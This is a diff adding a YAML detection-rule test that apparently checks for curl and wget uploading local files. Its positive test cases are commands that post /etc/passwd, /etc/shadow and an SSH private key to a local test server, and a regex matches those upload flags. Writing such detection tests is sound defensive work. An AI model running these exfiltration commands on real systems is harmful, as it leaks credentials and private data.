@@ -1,0 +1,41 @@
+name: curl-exfiltration
+title: File Exfiltration Via Curl Or Wget Upload
+rule_title: Local File Upload Via Curl Or Wget
+description: Detects curl or wget sending a local file in the request body (-F @, -T, --data @, --post-file), the simplest way to exfiltrate data over HTTP.
+mode: process
+image: alpine:3.20
+setup:
+- apk add -q strace curl wget
+- mkdir -p /srv /root/.ssh && echo ok > /srv/index.html && echo key > /root/.ssh/id_rsa
+prepare:
+- busybox httpd -p 127.0.0.1:8000 -h /srv
+positive:
+- curl -s --max-time 3 -F f=@/etc/passwd http://127.0.0.1:8000/u
+- curl -s --max-time 3 -T /etc/shadow http://127.0.0.1:8000/
+- curl -s --max-time 3 --data-binary @/root/.ssh/id_rsa http://127.0.0.1:8000/
+- curl -s --max-time 3 -d @/etc/passwd http://127.0.0.1:8000/
+- wget -q -T 3 -t 1 -O- --post-file=/etc/shadow http://127.0.0.1:8000/
+negative:
+- curl -s --max-time 3 http://127.0.0.1:8000/
+- curl -s --max-time 3 -o /tmp/out http://127.0.0.1:8000/index.html
+- curl -s --max-time 3 -d q=1 http://127.0.0.1:8000/
+- wget -q -T 3 -t 1 -O /tmp/x http://127.0.0.1:8000/
+detection:
+  selection_curl_img:
+    Image|endswith: /curl
+  selection_curl_upload:
+    CommandLine|re: (\s-F\s*\S*=@|\s-T\s*\S|--upload-file|--data(-binary|-raw|-urlencode)?[\s=]*@|\s-d\s*@|--json\s*@)
+  selection_wget:
+    Image|endswith: /wget
+    CommandLine|contains:
+    - --post-file
+    - --body-file
+  condition: all of selection_curl_* or selection_wget
+references:
+- https://github.com/redcanaryco/atomic-red-team/blob/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1048.003/T1048.003.md
+tags:
+- attack.exfiltration
+- attack.t1048.003
+level: medium
+falsepositives:
+- Scripts uploading backups or reports to internal web services
